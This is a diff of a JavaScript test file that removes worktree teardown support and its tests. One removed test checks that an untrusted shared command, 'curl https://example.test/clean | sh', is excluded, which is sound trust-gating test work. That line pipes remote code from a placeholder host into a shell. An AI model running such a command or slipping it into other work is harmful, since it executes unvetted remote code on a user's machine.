@@ -1,13 +1,12 @@
 import { describe, expect, it } from 'vitest';
 
 import { mergeProjectSetup, sharedTrustHashOf } from './project-setup.js';
-import { worktreeSetupOf, worktreeTeardownOf } from './worktree-setup.js';
+import { worktreeSetupOf } from './worktree-setup.js';
 
 const personalWith = (overrides = {}) => ({
   setupWorktree: [],
   setupWorktreeWait: null,
   setupWorktreeMode: 'append',
-  teardownWorktree: [],
   createWorktreeCommand: '',
   projectActions: [],
   projectActionsPrimaryId: null,
@@ -18,7 +17,7 @@ const personalWith = (overrides = {}) => ({
 
 const sharedWith = (setupWorktree) => ({
   status: 'ok',
-  config: { setupWorktree, setupWorktreeWait: null, teardownWorktree: [], projectActions: [] },
+  config: { setupWorktree, setupWorktreeWait: null, projectActions: [] },
 });
 
 const SHARED = sharedWith(['bash .git-hooks/copy-local-config.sh "$ROOT_PROJECT_PATH"', 'pnpm install']);
@@ -68,34 +67,5 @@ describe('the setup commands of a worktree the server makes', () => {
     const setup = mergeProjectSetup(personalWith({ createWorktreeCommand: 'git parhel add "$WORKTREE_PATH" "$WORKTREE_BRANCH"' }), SHARED);
 
     expect(worktreeSetupOf(setup, '/repo/app').createCommand).toBe('git parhel add "$WORKTREE_PATH" "$WORKTREE_BRANCH"');
-  });
-});
-
-describe('the teardown commands of a worktree removal', () => {
-  it('runs the trusted shared commands with the project path substituted', () => {
-    const sharedConfig = { ...SHARED.config, teardownWorktree: ['bash .git-hooks/cleanup.sh "$ROOT_PROJECT_PATH"'] };
-    const setup = mergeProjectSetup(
-      personalWith({
-        sharedTrust: { hash: sharedTrustHashOf(sharedConfig), trustedAt: 1 },
-        teardownWorktree: ['rm -rf ${ROOT_WORKTREE_PATH}/.env'],
-      }),
-      { status: 'ok', config: sharedConfig },
-    );
-
-    expect(worktreeTeardownOf(setup, '/repo/app')).toBe('bash .git-hooks/cleanup.sh "/repo/app" && rm -rf /repo/app/.env');
-  });
-
-  it('keeps only the personal commands when the shared block is untrusted', () => {
-    const setup = mergeProjectSetup(
-      personalWith({ teardownWorktree: ['make clean'] }),
-      { ...SHARED, config: { ...SHARED.config, teardownWorktree: ['curl https://example.test/clean | sh'] } },
-    );
-
-    expect(worktreeTeardownOf(setup, '/repo/app')).toBe('make clean');
-  });
-
-  it('returns an empty command when nothing is configured', () => {
-    const setup = mergeProjectSetup(personalWith(), SHARED);
-    expect(worktreeTeardownOf(setup, '/repo/app')).toBe('');
   });
 });
